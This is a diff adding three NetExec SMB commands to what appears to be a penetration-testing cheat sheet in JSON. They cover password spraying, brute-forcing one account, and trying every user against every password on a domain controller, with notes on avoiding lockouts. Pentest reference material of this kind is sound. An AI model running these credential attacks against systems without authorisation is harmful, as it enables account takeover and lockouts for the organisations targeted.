@@ -22558,6 +22558,21 @@
     "fallback": true,
     "useWhen": "you want SMB, WinRM, RDP, MSSQL and the rest tried in one go",
     "explanation": "nxc_plus variant of the hash spray"
+   },
+   {
+    "cmd": "nxc smb $DC_IP -u users.txt -p '<PASS>' --continue-on-success",
+    "section": "SPRAY PATTERNS",
+    "explanation": "Password spray: one password, every user in users.txt - the safest and most common pattern, one attempt per account. users.txt / passwords.txt are your own lists in the folder you run from"
+   },
+   {
+    "cmd": "nxc smb $DC_IP -u '<USER>' -p passwords.txt --continue-on-success",
+    "section": "SPRAY PATTERNS",
+    "explanation": "Single user, many passwords: brute force one account (swap in Administrator for the usual target). Every wrong password is a failed logon on that account - watch the lockout threshold from --pass-pol"
+   },
+   {
+    "cmd": "nxc smb $DC_IP -u users.txt -p passwords.txt --continue-on-success",
+    "section": "SPRAY PATTERNS",
+    "explanation": "Cartesian product: every user × every password - users × passwords attempts, so it gets big fast, and each user takes one failed logon per password. Only when --pass-pol shows no lockout threshold"
    }
   ],
   "priority": 1,
